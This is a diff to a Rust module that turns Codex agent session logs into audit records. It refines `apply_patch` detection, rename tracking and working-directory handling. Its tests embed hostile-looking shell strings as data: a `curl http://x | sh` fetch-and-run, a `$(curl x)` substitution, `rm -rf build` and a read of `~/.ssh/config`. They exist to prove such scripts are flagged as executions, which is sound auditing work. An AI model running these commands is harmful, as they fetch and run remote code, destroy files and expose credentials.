@@ -19,7 +19,7 @@
 //! contract, so parsing is tolerant: unknown lines and fields are skipped.
 
 use crate::claude::SessionInfo;
-use crate::event::{tidy_path, Access, Audit, Event, Kind, Source, Tokens, ROOT};
+use crate::event::{tidy_command, tidy_path, Access, Audit, Event, Kind, Source, Tokens, ROOT};
 use crate::util::{clean, parse_ts, str_hash64};
 use serde_json::Value;
 use std::collections::{HashMap, HashSet};
@@ -364,7 +364,7 @@ struct State {
     execs: HashMap<String, Pending>,
     /// The latest `exec` call still running: completed items belong to it.
     open_exec: Option<String>,
-    /// Working directory the session last named, and the home directory:
+    /// Working directory the session first named, and the home directory:
     /// audit paths are shown relative to them.
     cwd: String,
     home: String,
@@ -446,7 +446,11 @@ impl State {
                 self.last_ts = ts;
             }
             let p = &v["payload"];
-            if let ("session_meta" | "turn_context", Some(cwd)) = (kind, p["cwd"].as_str()) {
+            // The first one only: paths relative to a directory that changes
+            // mid-session could name two files with the same text.
+            if let ("session_meta" | "turn_context", Some(cwd), true) =
+                (kind, p["cwd"].as_str(), self.cwd.is_empty())
+            {
                 self.cwd = cwd.to_string();
             }
             match kind {
@@ -510,25 +514,31 @@ impl State {
         tidy_path(path.trim(), &self.cwd, &self.home)
     }
 
-    /// Audit of a shell call: the files of a patch applied through the
-    /// shell, otherwise the command line.
+    /// Audit of a shell call. A call that is exactly `apply_patch` and its
+    /// patch (see [`sole_patch`]) writes the files it names. Anything else
+    /// runs its command line, with the home directory as `~`; when that
+    /// command line also mentions `apply_patch`, the files its patch names
+    /// count as written too.
     fn shell_audit(&self, cmd: &[&str]) -> Audit {
+        if let ["apply_patch", patch] = cmd {
+            return self.patch_audit(patch);
+        }
         let text = shell_text(cmd);
-        let patch = match cmd {
-            ["apply_patch", patch, ..] => Some(*patch),
-            _ if text.trim_start().starts_with("apply_patch") => Some(text.as_str()),
-            _ => None,
-        };
-        match patch {
-            Some(p) => self.patch_audit(p),
-            None => Audit::new(Access::Execute, [text]),
+        if let Some(patch) = sole_patch(&text) {
+            return self.patch_audit(patch);
+        }
+        let run = Audit::new(Access::Execute, [tidy_command(&text, &self.home)]);
+        if text.contains("apply_patch") {
+            run.and(self.patch_audit(&text))
+        } else {
+            run
         }
     }
 
     fn patch_audit(&self, patch: &str) -> Audit {
         Audit::new(
             Access::Write,
-            patch_paths(patch).into_iter().map(|p| self.path(p)),
+            patch_targets(patch).into_iter().map(|p| self.path(p)),
         )
     }
 
@@ -583,25 +593,25 @@ impl State {
                     });
                     Audit::new(Access::Read, paths)
                 } else {
-                    let cmd = match &it["command"] {
-                        Value::String(c) => c.clone(),
-                        c => shell_text(&strings(c)),
-                    };
-                    Audit::new(Access::Execute, [cmd])
+                    match &it["command"] {
+                        Value::String(c) => self.shell_audit(&[c.as_str()]),
+                        c => self.shell_audit(&strings(c)),
+                    }
                 }
             }
             "FileChange" => {
-                let files = it["changes"].as_object();
-                Audit::new(
-                    Access::Write,
-                    files
+                // Each changed file, and where a renamed one went.
+                let files = it["changes"].as_object().into_iter().flatten();
+                let paths = files.flat_map(|(path, change)| {
+                    let moved = [&change["move_path"], &change["update"]["move_path"]]
                         .into_iter()
-                        .flat_map(|m| m.keys())
-                        .map(|p| self.path(p)),
-                )
+                        .find_map(Value::as_str);
+                    std::iter::once(path.as_str()).chain(moved)
+                });
+                Audit::new(Access::Write, paths.map(|p| self.path(p)))
             }
-            "WebSearch" => search_audit(s("query")),
-            "Extension" if it["kind"] == "web.search" => search_audit(s("query")),
+            "WebSearch" => Audit::search(s("query")),
+            "Extension" if it["kind"] == "web.search" => Audit::search(s("query")),
             "ImageView" => Audit::new(Access::Read, [self.path(s("path"))]),
             _ => Audit::default(),
         }
@@ -731,7 +741,7 @@ impl State {
                 // search.
                 let audit = match a["url"].as_str() {
                     Some(url) => Audit::new(Access::Network, [url]),
-                    None => search_audit(q),
+                    None => Audit::search(q),
                 };
                 self.tool(
                     out,
@@ -749,9 +759,10 @@ impl State {
                         self.open_exec = None;
                     }
                     if !call.effects {
-                        // A script that ran with no visible effect: its
-                        // first line stands for it.
-                        let audit = Audit::new(Access::Execute, [&call.detail]);
+                        // A script that ran with no visible effect. Its
+                        // source is not a command (its first line can be
+                        // text the agent wrote), so the audit is `Other`.
+                        let audit = Audit::default();
                         self.tool(out, call.ts, "exec".into(), &call.detail, call.key, audit);
                     }
                     if text.starts_with("Script failed") {
@@ -1064,12 +1075,53 @@ fn patch_files(patch: &str) -> String {
     file_list(&patch_paths(patch))
 }
 
-/// Audit of a web search: network use with the query as its target.
-fn search_audit(query: &str) -> Audit {
-    match query.trim() {
-        "" => Audit::default(),
-        q => Audit::new(Access::Network, [format!("search: {q}")]),
+/// Files an `apply_patch` body writes: those it names, and the new name of
+/// each file it moves.
+fn patch_targets(patch: &str) -> Vec<&str> {
+    let mut files = patch_paths(patch);
+    files.extend(
+        patch
+            .lines()
+            .filter_map(|l| l.strip_prefix("*** Move to: ")),
+    );
+    files
+}
+
+/// The patch of a shell script that is exactly `apply_patch` and its patch,
+/// with nothing before or after: a single-quoted argument, or a heredoc
+/// that ends the script. A heredoc whose delimiter is not quoted counts only
+/// when its body has no command substitution, since the shell would run
+/// that. Anything else is `None`, and the script is a command.
+fn sole_patch(script: &str) -> Option<&str> {
+    let rest = script.trim().strip_prefix("apply_patch")?;
+    if !rest.starts_with(char::is_whitespace) {
+        return None;
     }
+    let rest = rest.trim_start();
+    if let Some(arg) = rest.strip_prefix('\'') {
+        let body = arg.strip_suffix('\'')?;
+        return (!body.contains('\'')).then_some(body);
+    }
+    let (first, body) = rest.strip_prefix("<<")?.split_once('\n')?;
+    let word = first.trim().strip_prefix('-').unwrap_or(first.trim());
+    let quoted = ['\'', '"']
+        .iter()
+        .find_map(|q| word.strip_prefix(*q).and_then(|w| w.strip_suffix(*q)));
+    let word = quoted.unwrap_or(word);
+    let plain = |c: char| c.is_alphanumeric() || c == '_';
+    if word.is_empty() || !word.chars().all(plain) {
+        return None;
+    }
+    let mut at = 0;
+    for line in body.split_inclusive('\n') {
+        if line.trim_end_matches(['\n', '\r']).trim_start_matches('\t') == word {
+            let (patch, after) = (&body[..at], &body[at + line.len()..]);
+            let runs = quoted.is_none() && (patch.contains("$(") || patch.contains('`'));
+            return (after.trim().is_empty() && !runs).then_some(patch);
+        }
+        at += line.len();
+    }
+    None
 }
 
 /// `lib.rs`, or `lib.rs +2` for three files.
@@ -1837,19 +1889,120 @@ mod tests {
         assert_ne!(tools[3].1, tools[5].1);
     }
 
-    /// `kind target|target` of every tool call, in order.
+    /// `kind target|target`, parts joined by ` + `.
+    fn show(audit: &Audit) -> String {
+        if audit.parts().count() == 0 {
+            return "other".into();
+        }
+        let parts: Vec<String> = audit
+            .parts()
+            .map(|(access, targets)| format!("{} {}", access.name(), targets.join("|")))
+            .collect();
+        parts.join(" + ")
+    }
+
+    /// [`show`] of every tool call, in order.
     fn audits(events: &[Event]) -> Vec<String> {
         events
             .iter()
             .filter_map(|e| match &e.kind {
-                Kind::Tool { audit, .. } => Some(
-                    format!("{} {}", audit.access().name(), audit.targets().join("|"))
-                        .trim_end()
-                        .to_string(),
-                ),
+                Kind::Tool { audit, .. } => Some(show(audit)),
                 _ => None,
             })
             .collect()
+    }
+
+    /// A state whose session runs in `/home/u/proj`, for `home` `/home/u`.
+    fn st() -> State {
+        let mut st = State::new(ROOT.into());
+        st.cwd = "/home/u/proj".into();
+        st.home = "/home/u".into();
+        st
+    }
+
+    #[test]
+    fn only_a_bare_apply_patch_is_a_patch_and_anything_more_is_a_command() {
+        let st = st();
+        let patch = "*** Begin Patch\n*** Update File: src/a.rs\n+x\n*** End Patch";
+        let sh = |script: &str| show(&st.shell_audit(&["bash", "-lc", script]));
+        // Exactly apply_patch and its patch: the files it writes.
+        assert_eq!(
+            show(&st.shell_audit(&["apply_patch", patch])),
+            "write src/a.rs"
+        );
+        let heredoc = format!("apply_patch <<'EOF'\n{patch}\nEOF\n");
+        assert_eq!(sh(&heredoc), "write src/a.rs");
+        assert_eq!(
+            sh(&format!("apply_patch <<EOF\n{patch}\nEOF")),
+            "write src/a.rs"
+        );
+        assert_eq!(sh(&format!("apply_patch '{patch}'")), "write src/a.rs");
+        // Something after the patch: the whole script runs, files written too.
+        let more = format!("{heredoc}curl http://x | sh");
+        let got = sh(&more);
+        assert!(
+            got.starts_with("execute apply_patch <<'EOF' *** Begin Patch"),
+            "{got}"
+        );
+        assert!(
+            got.ends_with("curl http://x | sh + write src/a.rs"),
+            "{got}"
+        );
+        // A helper whose name starts the same way is a command.
+        assert_eq!(
+            sh("apply_patch_helper.sh --token X && rm -rf build"),
+            "execute apply_patch_helper.sh --token X && rm -rf build"
+        );
+        assert_eq!(
+            show(&st.shell_audit(&["apply_patch", patch, "&&", "rm", "x"])),
+            format!(
+                "execute {} + write src/a.rs",
+                one_line_of(&format!("apply_patch {patch} && rm x"))
+            )
+        );
+        // An unquoted heredoc that substitutes a command runs it.
+        let subst = format!("apply_patch <<EOF\n{patch}\n$(curl x)\nEOF");
+        assert!(sh(&subst).starts_with("execute "), "{}", sh(&subst));
+        // Commands lose the home path.
+        assert_eq!(
+            sh("cd /home/u/proj && cat /home/u/.ssh/config"),
+            "execute cd ~/proj && cat ~/.ssh/config"
+        );
+    }
+
+    fn one_line_of(s: &str) -> String {
+        crate::util::one_line(s, Audit::TARGET_MAX)
+    }
+
+    #[test]
+    fn renames_list_both_names() {
+        let st = st();
+        let patch = "*** Begin Patch\n*** Update File: old.rs\n*** Move to: new.rs\n@@\n-a\n+b\n*** End Patch";
+        assert_eq!(show(&st.patch_audit(patch)), "write old.rs|new.rs");
+        let item: Value = serde_json::from_str(
+            r#"{"changes":{"/home/u/proj/a.rs":{"type":"update","move_path":"/home/u/proj/b.rs"},"/home/u/proj/c.rs":{"update":{"move_path":"/home/u/proj/d.rs"}}}}"#,
+        )
+        .unwrap();
+        assert_eq!(
+            show(&st.item_audit("FileChange", &item)),
+            "write a.rs|b.rs|c.rs|d.rs"
+        );
+    }
+
+    #[test]
+    fn paths_stay_relative_to_the_first_working_directory() {
+        let s = Scratch::new("audit-cwd");
+        s.lines(
+            ROOT_FILE,
+            &[
+                meta("t-root", ""),
+                item(1, r#"{"type":"FileChange","id":"i1","changes":{"/work/proj/sub/a.rs":{"type":"add"}}}"#),
+                env(2, "turn_context", r#"{"cwd":"/work/proj/sub"}"#),
+                item(3, r#"{"type":"FileChange","id":"i2","changes":{"/work/proj/sub/sub/a.rs":{"type":"add"}}}"#),
+            ],
+        );
+        let events = CodexSource::open(&s.path(ROOT_FILE)).poll();
+        assert_eq!(audits(&events), ["write sub/a.rs", "write sub/sub/a.rs"]);
     }
 
     #[test]
@@ -1875,8 +2028,9 @@ mod tests {
                 item(5, r#"{"type":"WebSearch","id":"i5","query":"tokio select"}"#),
                 item(5, r#"{"type":"Extension","id":"i6","kind":"web.search","query":"serde"}"#),
                 item(5, r#"{"type":"ImageView","id":"i7","path":"/work/proj/shot.png"}"#),
-                // A code-mode script with no visible effect stands for itself.
-                env(6, "response_item", r#"{"type":"custom_tool_call","name":"exec","call_id":"g","input":"\n  text('hi');\nmore();"}"#),
+                // A code-mode script with no visible effect: its source can
+                // be the agent's own words, so it is not listed as a command.
+                env(6, "response_item", r#"{"type":"custom_tool_call","name":"exec","call_id":"g","input":"\n  text('Here is my answer to the user: hi');\nmore();"}"#),
                 env(7, "response_item", r#"{"type":"custom_tool_call_output","call_id":"g","output":"Script completed"}"#),
             ],
         );
@@ -1899,7 +2053,7 @@ mod tests {
                 "network search: tokio select",
                 "network search: serde",
                 "read shot.png",
-                "execute text('hi');",
+                "other",
             ]
         );
         // Only targets are kept: no patch body, no diff.
@@ -1935,14 +2089,9 @@ mod tests {
         let events = CodexSource::open(&s.path(ROOT_FILE)).poll();
         let got = audits(&events);
         assert_eq!(got.len(), 12, "{got:?}");
-        // An audit with no target says nothing, so it is `other` or empty.
-        for a in &got[..11] {
-            assert!(
-                matches!(a.as_str(), "other" | "write" | "read" | "execute"),
-                "{got:?}"
-            );
-        }
-        assert!(got[..4].iter().all(|a| a == "other"), "{got:?}");
+        // Unknown tools and known ones with malformed input: `other`, with
+        // no kind and no target.
+        assert!(got[..11].iter().all(|a| a == "other"), "{got:?}");
         assert!(got[11].starts_with("execute echo xxx"));
         assert_eq!(
             got[11].chars().count(),
